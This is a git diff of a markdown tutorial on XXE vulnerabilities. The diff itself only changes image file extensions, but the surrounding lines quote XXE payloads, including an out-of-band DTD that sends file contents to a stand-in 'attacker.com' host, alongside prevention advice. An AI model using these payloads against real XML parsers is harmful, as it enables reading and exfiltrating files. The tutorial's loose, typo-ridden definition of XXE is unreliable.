@@ -219,7 +219,7 @@ The input will be treat like a normal string not query.
 
 ___XXE___  is a web security vulnerability that can cuase network resource unavailable to its intended users by temporarily or indefinitely disrupting services of a host connected to the Internet ___(DoS Attack or Denial of Service attack)___. Moreover, attacker can access to local or remote files and services, by abusing a widely available, rarely used feature in XML parsers.
 
-![xxe1](xxe1.png)
+![xxe1](xxe1.jpg)
 
 __What is XML?__
 
@@ -326,7 +326,7 @@ ___Attack Request___
 ```
 Suppose this XML input containing a reference to an external entity, that can process by a weakly configured XML parse. It will return result as the picture below.
 
-![xml](xml.png)
+![xml](xml.jpg)
 
 However, it is limited for attacker by the file must not contain XML special character such as ___<, > and &___. In contrast, in PHP application, they can easily break the limitaion by using __"PHP protocol wrappers"__
 
@@ -343,7 +343,7 @@ POST http://example.com/xml.php HTTP/1.1
 </foo>
 ```
 ___Response___
-![response](xml_response.png)
+![response](xml_response.jpg)
 
 ### __<u>Evolved XXE Attacks - Direct Feedback Channel</u>__
 Using ___"![CDATA["___ as charater data, we are also able to include som special charaters in the response message.
@@ -366,7 +366,7 @@ __Parameter.dtd on attacker's server__
 ```XML
 <?xml version="1.0" encoding="utf-8"?><!ENTITY all '%start;%goodies;%end;'>
 ```
-![picture](direct.png)
+![picture](direct.jpg)
 
 __<u>Evolved XXE Attacks -Out of Band Channel</u>__
 
@@ -393,7 +393,7 @@ ___Attacker's DTD___
 <!ENTITY % all "<!ENTITY send SYSTEM 'http://attacker.com/?collect=%file;'>">
 %all;
 ```
-![oobc picture](oobc.png)
+![oobc picture](oobc.jpg)
 
 ## How to prevent XXE
 + use another data formats that is complex less than ___XML___, such as ___JSON___.
